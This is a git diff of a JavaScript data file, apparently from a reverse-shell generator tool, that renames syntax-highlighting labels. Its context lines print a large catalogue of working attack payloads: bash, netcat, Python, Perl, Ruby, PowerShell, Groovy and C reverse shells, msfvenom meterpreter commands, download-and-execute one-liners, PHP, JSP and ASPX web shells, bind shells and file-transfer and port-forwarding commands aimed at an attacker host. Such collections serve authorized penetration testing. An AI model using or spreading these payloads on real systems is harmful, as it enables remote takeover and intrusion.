@@ -5,42 +5,42 @@ const reverseShells = {
                 "title": "/dev/tcp redirect (Linux)",
                 "platform": "Linux/Unix",
                 "command": `bash -i >& /dev/tcp/{{LHOST}}/{{LPORT}} 0>&1`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Bash TCP Linux"
             },
             {
                 "title": "mkfifo + nc pipe (Linux)",
                 "platform": "Linux/Unix",
                 "command": `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f | bash -i 2>&1 | nc {{LHOST}} {{LPORT}} >/tmp/f`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Bash mkfifo Linux"
             },
             {
                 "title": "fd 196 (Bash 4.0+, Linux)",
                 "platform": "Linux/Unix, Bash 4.0+",
                 "command": `0<&196;exec 196<>/dev/tcp/{{LHOST}}/{{LPORT}};bash <&196 >&196 2>&196`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Bash TCP 4.0+ Linux"
             },
             {
                 "title": "fd 5 read loop (Linux)",
                 "platform": "Linux/Unix",
                 "command": `exec 5<>/dev/tcp/{{LHOST}}/{{LPORT}};cat <&5 | while read line; do $line 2>&5 >&5; done`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Bash TCP 2 Linux"
             },
             {
                 "title": "fd 5 interactive (Linux)",
                 "platform": "Linux/Unix",
                 "command": `bash -i 5<> /dev/tcp/{{LHOST}}/{{LPORT}} 0<&5 1>&5 2>&5`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Bash TCP 3 Linux"
             },
             {
                 "title": "/dev/udp redirect (Linux)",
                 "platform": "Linux/Unix",
                 "command": `bash -i >& /dev/udp/{{LHOST}}/{{LPORT}} 0>&1`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Bash UDP Linux"
             },
         ],
@@ -58,7 +58,7 @@ python3 -m http.server 80
 
 # 3. Execute (target machine)
 IEX(New-Object Net.WebClient).DownloadString('http://{{LHOST}}:80/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress {{LHOST}} -Port {{LPORT}}`,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "Nishang reverse shell"
             },
             {
@@ -88,7 +88,7 @@ $TCPClient.Close();
 $NetworkStream.Close();
 $StreamReader.Close(); 
 $StreamWriter.Close()`,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "PowerShell 2.0+ TCP"
             },
             {
@@ -117,7 +117,7 @@ $StreamWriter.Close()`,
     Write-Error "An error occurred: $_"
 }
 `,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "PowerShell 2.0+ nop"
             },
             {
@@ -132,7 +132,7 @@ $client = New-Object System.Net.Sockets.TCPClient("{{LHOST}}",{{LPORT}});$stream
 # 3. run the payload on the target machine
 powershell -enc $EncodedText
 `,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "powershell 1 liner encoded"
             },
         ],
@@ -146,7 +146,7 @@ msfvenom -p linux/x64/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f
 # 2. Generate the payload for x86 architecture
 msfvenom -p linux/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f elf > meterpreterx86.elf
 `,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "msfvenom meterpreter | .elf - 32 bit/ 64 bit"
             },
             {
@@ -157,7 +157,7 @@ msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} 
 
 # 2. Generate the payload for x86 architecture
 msfvenom -p windows/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > meterpreterx86.exe`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "msfvenom meterpreter | .exe - 32 bit/ 64 bit"
             },
             {
@@ -168,7 +168,7 @@ msfvenom -p linux/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f elf >
                 
 # 2. Generate the payload for x86 architecture
 msfvenom -p linux/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f elf > shellx86.elf`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "msfvenom shell_reverse_tcp | .elf - 32 bit/ 64 bit"
             },
             {
@@ -185,7 +185,7 @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f dll
 
 # 4. Generate a .dll file for Windows (x86)
 msfvenom -p windows/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f dll -o file.dll`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "msfvenom shell + dll - 32 bit/ 64 bit"
             },
         ],
@@ -194,21 +194,21 @@ msfvenom -p windows/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f dll -o 
                 "title": "nc -e /bin/bash (Linux)",
                 "platform": "Linux/Unix",
                 "command": `nc {{LHOST}} {{LPORT}} -e /bin/bash`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Netcat TCP Linux"
             },
             {
                 "title": "nc.exe -e (Windows)",
                 "platform": "Windows",
                 "command": `nc.exe {{LHOST}} {{LPORT}} -e /bin/bash`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Netcat TCP Windows"
             },
             {
                 "title": "nc -c /bin/bash (Linux)",
                 "platform": "Linux/Unix",
                 "command": `nc -c /bin/bash {{LHOST}} {{LPORT}}`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Netcat -c Linux"
             }
         ],
@@ -217,14 +217,14 @@ msfvenom -p windows/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f dll -o 
                 "title": "ncat -e /bin/bash (Linux)",
                 "platform": "Linux/Unix",
                 "command": `ncat {{LHOST}} {{LPORT}} -e /bin/bash`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Ncat TCP Linux"
             },
             {
                 "title": "ncat.exe -e (Windows)",
                 "platform": "Windows",
                 "command": `ncat.exe {{LHOST}} {{LPORT}} -e /bin/bash`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Ncat TCP Windows"
             },
         ],
@@ -241,7 +241,7 @@ if(connect(S,sockaddr_in($p,inet_aton($i)))){
     open(STDERR,">&S");
     exec("bash -i");
 };'`,
-                "highlight": "language-perl",
+                "highlight": synt_perl,
                 "shorttag": "Perl TCP Linux"
             },
             {
@@ -252,7 +252,7 @@ $c=new IO::Socket::INET(PeerAddr,"{{LHOST}}:{{LPORT}}");
 STDIN->fdopen($c,r);
 $~->fdopen($c,w);
 system$_ while<>'`,
-                "highlight": "language-perl",
+                "highlight": synt_perl,
                 "shorttag": "Perl IO Linux"
             }
         ],
@@ -320,7 +320,7 @@ int ReverShell(const char* CLIENT_IP, int CLIENT_PORT) {
 void ExecuteShell(){
     ReverShell("{{LHOST}}", {{LPORT}});
 }`,
-                "highlight": "language-c",
+                "highlight": synt_c,
                 "shorttag": "C TCP Windows"
             }
 
@@ -352,7 +352,7 @@ try:
     p.wait() 
 except KeyboardInterrupt: 
     s.close()`,
-                "highlight": "language-python",
+                "highlight": synt_python,
                 "shorttag": "Python3 threading"
             },
             {
@@ -363,7 +363,7 @@ s=socket.socket();
 s.connect(("{{LHOST}}",{{LPORT}}));
 [os.dup2(s.fileno(),f)for f in(0,1,2)];
 pty.spawn("bash")`,
-                "highlight": "language-python",
+                "highlight": synt_python,
                 "shorttag": "Python3 pty"
             },
             {
@@ -376,7 +376,7 @@ s=socket.socket();
 s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));
 [os.dup2(s.fileno(),fd) for fd in (0,1,2)];
 pty.spawn("bash")'`,
-                "highlight": "language-python",
+                "highlight": synt_python,
                 "shorttag": "Python3 TCP Linux"
             },
             {
@@ -390,7 +390,7 @@ os.dup2(s.fileno(),1);
 os.dup2(s.fileno(),2);
 import pty; 
 pty.spawn("bash")'`,
-                "highlight": "language-python",
+                "highlight": synt_python,
                 "shorttag": "Python3 TCP Unix"
             },
             {
@@ -401,7 +401,7 @@ s=socket.socket();
 s.connect(("{{LHOST}}",{{LPORT}}));
 [os.dup2(s.fileno(),f)for f in(0,1,2)];
 pty.spawn("bash")'`,
-                "highlight": "language-python",
+                "highlight": synt_python,
                 "shorttag": "Python3 pty"
             },
         ],
@@ -441,7 +441,7 @@ loop do
   end
 end
 `,
-                "highlight": "language-bash",
+                "highlight": synt_bash,
                 "shorttag": "ruby TCP Windows & Linux"
             }
         ],
@@ -453,7 +453,7 @@ end
 int port={{LPORT}};
 String cmd="cmd.exe";
 Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();`,
-                "highlight": "language-bash",
+                "highlight": synt_bash,
                 "shorttag": "Groovy TCP Windows"
             },
             {
@@ -463,7 +463,7 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 int port={{LPORT}};
 String cmd="/bin/bash";
 Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();`,
-                "highlight": "language-bash",
+                "highlight": synt_bash,
                 "shorttag": "Groovy TCP Linux"
             }
         ],
@@ -505,7 +505,7 @@ if(cmd != null) {
     <input type="text" name="cmd" size="50">
     <input type="submit" value="Execute">
 </form>`,
-                "highlight": "language-xml",
+                "highlight": synt_xml,
                 "shorttag": "JSP web and reverse shell"
             },
         ],
@@ -691,7 +691,7 @@ if(cmd != null) {
 </body>
 </html>
 `,
-                "highlight": "language-xml",
+                "highlight": synt_xml,
                 "shorttag": "ASPX web shell - authenticated"
             },
             {
@@ -859,7 +859,7 @@ if(cmd != null) {
 </body>
 </html>
 `,
-                "highlight": "language-xml",
+                "highlight": synt_xml,
                 "shorttag": "ASPX web shell - unauthenticated"
             }
         ],
@@ -1056,14 +1056,14 @@ function printit ($string) {
 }
 
 ?>`,
-                "highlight": "language-php",
+                "highlight": synt_php,
                 "shorttag": "PHP reverse Linux"
             },
             {
                 "title": "fsockopen one-liner (Linux, php)",
                 "platform": "Linux/Unix",
                 "command": `php -r '$sock=fsockopen("{{LHOST}}",{{LPORT}});exec("/bin/bash <&3 >&3 2>&3");'`,
-                "highlight": "language-php",
+                "highlight": synt_php,
                 "shorttag": "PHP reverse local Linux"
             },
             {
@@ -1172,7 +1172,7 @@ if (!empty($method) && !empty($cmd)) {
 </body>
 </html>
 `,
-                "highlight": "language-php",
+                "highlight": synt_php,
                 "shorttag": "PHP web shell"
             },
             {
@@ -1191,7 +1191,7 @@ if(isset($_GET['m'],$_GET['c'])){
   echo "</pre>";
 }else echo "Usage: ?m=exec&c=whoami";
 ?>`,
-                "highlight": "language-php",
+                "highlight": synt_php,
                 "shorttag": "PHP web shell"
             },
             {
@@ -1202,7 +1202,7 @@ if(isset($_GET['m'],$_GET['c'])){
 
 # 2. using an integer > ?0=id
 <?php echo system($_GET[0]) ?>`,
-                "highlight": "language-php",
+                "highlight": synt_php,
                 "shorttag": "PHP web shell"
             }
         ],
@@ -1231,7 +1231,7 @@ while ($p = accept(C,S)) {
 '
 # Connect from attacker
 nc {{RHOST}} {{RPORT}}`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Perl TCP Bind shell"
             }
         ],
@@ -1246,7 +1246,7 @@ while True: d=c.recv(1024).decode();p=sp.Popen(d,shell=True,stdout=sp.PIPE,stder
 # Connect from attacker
 nc {{RHOST}} {{RPORT}}
 `,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Python single line"
             }
         ],
@@ -1263,7 +1263,7 @@ socket_write($cl,$m,strlen($m));}}'
 # Connect from attacker
 nc {{RHOST}} {{RPORT}}
 `,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "PHP bind shell"
             }
         ],
@@ -1277,7 +1277,7 @@ ruby -rsocket -e 'f=TCPServer.new({{RPORT}}); s=f.accept; [0, 1, 2].each { |fd| 
 # Connect from attacker
 nc {{RHOST}} {{RPORT}}
 `,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Ruby bind shell"
             }
         ],
@@ -1291,7 +1291,7 @@ nc -nlvp {{RPORT}} -e /bin/bash
 # Connect from attacker
 nc {{RHOST}} {{RPORT}}
 `,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Netcat Traditional"
             }
         ],
@@ -1306,7 +1306,7 @@ rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc -lvp {{RPORT}} >/tmp/f
 nc {{RHOST}} {{RPORT}}
 
 `,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Netcat OpenBsd"
             }
         ],
@@ -1319,7 +1319,7 @@ socat TCP-LISTEN:{{RPORT}},reuseaddr,fork EXEC:/bin/sh,pty,stderr,setsid,sigint,
 
 # Connect from attacker
 socat FILE:\`tty\`,raw,echo=0 TCP:{{RHOST}}:{{RPORT}}`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Socat bind shell"
             }
         ],
@@ -1341,7 +1341,7 @@ powercat -l -p {{RPORT}} -e powershell
 
 # Connect from attacker
 nc {{RHOST}} {{RPORT}}`,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "Powershell bind shell"
             }
         ]
@@ -1356,7 +1356,7 @@ const transferMethods = {
                 "platform": "Linux/Unix",
                 "command": `# Using /dev/tcp
 { exec 3<> /dev/tcp/{{LHOST}}/80 && printf '%s\\r\\n' 'GET /{filepath} HTTP/1.1' 'Host: host' 'Connection: close' '' >&3 && cat <&3 && exec 3<&-; } > {newfilename}`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "/dev/tcp"
             },
             {
@@ -1364,7 +1364,7 @@ const transferMethods = {
                 "platform": "Linux/Unix",
                 "command": `# Using Telnet
 (echo "GET /{filepath} HTTP/1.1"; echo ""; sleep 1) | telnet {{LHOST}} 80 > {newfilename}`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Telnet"
             },
             {
@@ -1372,7 +1372,7 @@ const transferMethods = {
                 "platform": "Linux/Unix",
                 "command": `# Using Wget
 wget http://{{LHOST}}:80/{filepath} -O {newfilename}`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Wget"
             },
             {
@@ -1380,7 +1380,7 @@ wget http://{{LHOST}}:80/{filepath} -O {newfilename}`,
                 "platform": "Linux/Unix",
                 "command": `# Using Curl
 curl http://{{LHOST}}:80/{filepath} -o {newfilename}`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Curl"
             },
             {
@@ -1394,7 +1394,7 @@ mount -t cifs //{{LHOST}}/{sharename} /mnt/{sharename} -o ro,vers=2.0
 
 # 3. copy the file from the local file path to the victim machine
 cp {filepath} {newfilename}`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "Smb share"
             },
 
@@ -1404,35 +1404,35 @@ cp {filepath} {newfilename}`,
                 "title": "Transfer via Certutil",
                 "platform": "Windows",
                 "command": `certutil -urlcache -f http://{{LHOST}}:80/{filepath} {newfilename}`,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "CMD"
             },
             {
                 "title": "Transfer via Curl",
                 "platform": "Windows",
                 "command": `curl http://{{LHOST}}:80/{filepath} -o {newfilename}`,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "Curl"
             },
             {
                 "title": "Transfer via IWR (Powershell)",
                 "platform": "Windows",
                 "command": `iwr -uri http://{{LHOST}}:80/{filepath} -Outfile {newfilename}`,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "iwr"
             },
             {
                 "title": "Transfer via Net.WebClient (Powershell)",
                 "platform": "Windows",
                 "command": `(New-Object Net.WebClient).DownloadFile("http://{{LHOST}}:80/{filepath}","{newfilename}")`,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "PowerShell"
             },
             {
                 "title": "Transfer via Invoke-WebRequest (Powershell)",
                 "platform": "Windows",
                 "command": `Invoke-WebRequest -Uri http://{{LHOST}}:80/{filepath} -OutFile {newfilename}`,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "PowerShell"
             },
             {
@@ -1440,7 +1440,7 @@ cp {filepath} {newfilename}`,
                 "platform": "Windows",
                 "command": `# The file to download should be in human-readable format (e.g. : shell.ps1)
 IEX(New-Object System.Net.WebClient).DownloadString('http://{{LHOST}}:80/{filepath}')`,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "PowerShell"
             },
             {
@@ -1454,7 +1454,7 @@ net use Z: \\\\{{LHOST}}\\{sharename}
 
 # 3. copy the file from the network share on the victim machine
 copy Z:\\{filepath} {newfilename}`,
-                "highlight": powershell,
+                "highlight": synt_powershell,
                 "shorttag": "PowerShell"
             },
         ],
@@ -1613,7 +1613,7 @@ def main():
 
 if __name__ == "__main__":
     main()`,
-                "highlight": "language-python",
+                "highlight": synt_python,
                 "shorttag": "python3 upload server"
             },
             {
@@ -1647,7 +1647,7 @@ fi
 
 echo "[+] uploading $FILE -> $URL"
 curl -sS --fail -F "file=@\$\{FILE\}" "$URL"`,
-                "highlight": "language-bash",
+                "highlight": synt_bash,
                 "shorttag": "Linux - upload file"
             },
             {
@@ -1716,7 +1716,7 @@ try {
     Write-Host "[-] upload failed: $($_.Exception.Message)" -ForegroundColor Red
     exit 1
 }`,
-                "highlight": "language-powershell",
+                "highlight": synt_powershell,
                 "shorttag": "Windows - upload file"
             }
         ],
@@ -1726,7 +1726,7 @@ try {
                 "platform": "linux",
                 "command": `# forward port 445 on your attacker machine to port 445 on the target IP-adress 
 socat TCP-LISTEN:445,fork,reuseaddr tcp:<TARGET_IP>:445`,
-                "highlight": bash,
+                "highlight": synt_bash,
                 "shorttag": "socat port forwarding"
             }
         ],
